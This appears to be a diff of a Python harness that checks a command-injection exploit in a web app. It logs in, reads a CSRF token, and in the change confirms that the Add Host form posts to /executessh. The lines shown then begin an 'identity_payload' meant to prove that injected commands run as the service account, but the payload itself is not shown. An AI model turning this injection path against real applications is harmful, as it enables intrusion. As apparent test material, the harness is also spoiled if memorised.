@@ -127,15 +127,10 @@ def main():
     assert csrf_match, "dashboard did not expose the session CSRF token"
     csrf = csrf_match.group(1)
 
-    # Exercise the ordinary host-registration workflow before the exploit path.
-    status, _ = form_post(
-        "/addhost",
-        {"hostname": "ci-node-01", "username": "deploy", "_csrf": csrf},
-        cookie,
-    )
-    assert status == 302, f"normal Add Host flow returned {status}"
-    status, body = request("/admin", cookie=cookie)
-    assert status == 200 and b"ci-node-01" in body, "new host was not persisted in the workspace"
+    # /addhost is the original view route; its maintenance form posts to /executessh.
+    status, addhost_body = request("/addhost", cookie=cookie)
+    assert status == 200, f"authenticated /addhost view returned {status}"
+    assert b"Add Host" in addhost_body and b'action="/executessh"' in addhost_body, "Add Host view is incomplete"
 
     # Prove the injected command runs as the real application service account.
     identity_payload = (
